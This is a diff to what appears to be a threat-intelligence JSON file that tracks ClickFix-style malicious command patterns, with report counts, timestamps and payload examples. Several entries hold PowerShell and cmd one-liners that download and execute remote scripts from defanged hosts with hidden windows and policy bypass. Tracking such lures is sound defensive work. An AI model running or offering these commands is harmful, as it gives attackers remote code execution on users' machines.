@@ -837,11 +837,10 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 3,
-    "ReportCount": 15,
-    "FirstSeen": "2026-12-08T09:20:01.552000+00:00",
+    "ReportCount": 14,
+    "FirstSeen": "2026-12-08T11:12:02.428000+00:00",
     "LastSeen": "2026-12-11T22:51:18.530000+00:00",
     "ReportIds": [
-      "cmxehngmv05sm0oml3psqwtb3",
       "cmxelnih405ts0omlh53xfnp8",
       "cmxge2fk8033c0omln3w22wvp",
       "cmxgfujkd04i90omlm5qr7o9f",
@@ -1485,19 +1484,6 @@
     ]
   },
   {
-    "Pattern": "powershell -nop -w hidden -c \"IEX(New-Object Net.WebClient).DownloadString('<URL>')\" Press Win + R Ctrl + V...",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-08T09:04:37.075000+00:00",
-    "LastSeen": "2026-12-08T09:04:37.075000+00:00",
-    "ReportIds": [
-      "cmxeh3n9805l80omlgqdh3z3n"
-    ],
-    "PayloadExamples": [
-      "powershell -nop -w hidden -c \"IEX(New-Object Net.WebClient).DownloadString('https://securefileproof[.]date/xcv/loader.ps1')\" Press Win + R Ctrl + V..."
-    ]
-  },
-  {
     "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -1508,19 +1494,6 @@
     ],
     "PayloadExamples": [
       "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit"
-    ]
-  },
-  {
-    "Pattern": "powershell -w hidden -ep bypass -c $url='<URL>'; iex (iwr $url -UseBasicParsing).Content",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-08T09:03:37.368000+00:00",
-    "LastSeen": "2026-12-08T09:03:37.368000+00:00",
-    "ReportIds": [
-      "cmxeh2d9105kj0omlosdul43k"
-    ],
-    "PayloadExamples": [
-      "powershell -w hidden -ep bypass -c $url='http://192[.]168[.]91[.]130/payload/win22.txt'; iex (iwr $url -UseBasicParsing).Content"
     ]
   },
   {
